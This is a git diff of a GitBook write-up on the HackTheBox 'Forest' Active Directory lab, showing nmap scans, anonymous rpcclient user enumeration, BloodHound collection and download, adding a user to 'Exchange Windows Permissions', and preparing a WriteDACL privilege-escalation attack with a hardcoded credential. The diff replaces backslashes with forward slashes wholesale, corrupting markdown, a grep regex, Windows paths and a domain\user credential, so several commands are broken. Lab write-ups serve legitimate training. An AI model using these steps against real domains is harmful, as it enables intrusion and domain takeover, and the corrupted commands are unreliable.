@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Forest HackTheBox Easy Windows machine writeup covering AXFR - Domain Zone
   Transfer Attack (Failed), RPC enumeration - Getting valid domain users,
@@ -69,12 +69,12 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.161 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1561).png" alt=""><figcaption></figcaption></figure>
 
-**Analysis of open ports with extractport:**\
+**Analysis of open ports with extractport:**/
 Using the extractport function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (1562).png" alt=""><figcaption></figcaption></figure>
 
-**Port Version Scan with Nmap :**\
+**Port Version Scan with Nmap :**/
 Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
@@ -95,12 +95,12 @@ crackmapexec cmb 10.10.10.161
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1564).png" alt=""><figcaption></figcaption></figure></div>
 
-To resolve domain names to IP addresses via DNS, the domain name associated with its IP address\
+To resolve domain names to IP addresses via DNS, the domain name associated with its IP address/
 is inserted into the `/etc/hosts` file.
 
 <figure><img src="../../../.gitbook/assets/image (1566).png" alt=""><figcaption></figcaption></figure>
 
-\*\*Exploration of SMB shares on the network to identify shared resources but no results. \*\*
+/*/*Exploration of SMB shares on the network to identify shared resources but no results. /*/*
 
 ```bash
 crackmapexec smb 10.10.10.161 --shares
@@ -138,7 +138,7 @@ rpcclient -U "" 10.10.10.161 -N -c 'enumdomgroups'
 We will use `grep` to filter user names, then insert these data into a file
 
 ```bash
-rpcclient -U "" 10.10.10.161 -N -c 'enumdomusers' | grep -oP '\[.*?\]' | grep -v 0x | tr -d '[]' > users
+rpcclient -U "" 10.10.10.161 -N -c 'enumdomusers' | grep -oP '/[.*?/]' | grep -v 0x | tr -d '[]' > users
 ```
 
 <figure><img src="../../../.gitbook/assets/image (1568).png" alt=""><figcaption></figcaption></figure>
@@ -189,9 +189,9 @@ neo4j console &> /dev/null & disown
 lsof -i:7474
 ```
 
-\*\*Log in to Bloodhound with the names neo4j:neo4j. \*\*
+/*/*Log in to Bloodhound with the names neo4j:neo4j. /*/*
 
-![](https://hacking-notes-jordan.gitbook.io/~gitbook/image?url=https:%2F%2F3892280740-files.gitbook.io%2F%7E%2Ffiles%2Fv0%2Fb%2Fgitbook-x-prod.appspot.com%2Fo%2Fspaces%252FOeqybfPyWliD6m1hbKa3%252Fuploads%252F5FZcDczkNZW0GsV9GveF%252Fimage.png%3Falt=media%26token=5de0c395-08b3-4abc-b373-683dddae7528\&width=300\&dpr=4\&quality=100\&sign=24bf837c04919e72ec25399b5eb63e0e4c1ea9abe1362606119b2c5ac4d8fd74)
+![](https://hacking-notes-jordan.gitbook.io/~gitbook/image?url=https:%2F%2F3892280740-files.gitbook.io%2F%7E%2Ffiles%2Fv0%2Fb%2Fgitbook-x-prod.appspot.com%2Fo%2Fspaces%252FOeqybfPyWliD6m1hbKa3%252Fuploads%252F5FZcDczkNZW0GsV9GveF%252Fimage.png%3Falt=media%26token=5de0c395-08b3-4abc-b373-683dddae7528/&width=300/&dpr=4/&quality=100/&sign=24bf837c04919e72ec25399b5eb63e0e4c1ea9abe1362606119b2c5ac4d8fd74)
 
 **Lancement de Bloodhound.**
 
@@ -228,12 +228,12 @@ Invoke-BloodHound -CollectionMethod All
 #### We transfer the zip file to our team.
 
 ```bash
-download C:\Users\svc-alfresco\Desktop\bh\20240329121547_BloodHound.zip data.zip
+download C:/Users/svc-alfresco/Desktop/bh/20240329121547_BloodHound.zip data.zip
 ```
 
 <figure><img src="../../../.gitbook/assets/image (2123).png" alt=""><figcaption></figcaption></figure>
 
-\*\*Import zip file in Bloodhound. \*\*
+/*/*Import zip file in Bloodhound. /*/*
 
 <figure><img src="../../../.gitbook/assets/image (1555).png" alt=""><figcaption></figcaption></figure>
 
@@ -281,7 +281,7 @@ net group "Exchange Windows Permissions" jordanmacia /add
 
 ```bash
 $SecPassword = ConvertTo-SecureString 'password123$' -AsPlainText -Force
-$Cred = New-Object System.Management.Automation.PSCredential('htb.local\jordanmacia', $SecPassword)
+$Cred = New-Object System.Management.Automation.PSCredential('htb.local/jordanmacia', $SecPassword)
 ```
 
 Preparing WriteDACL attack using PowerView.ps1 to add functionality.
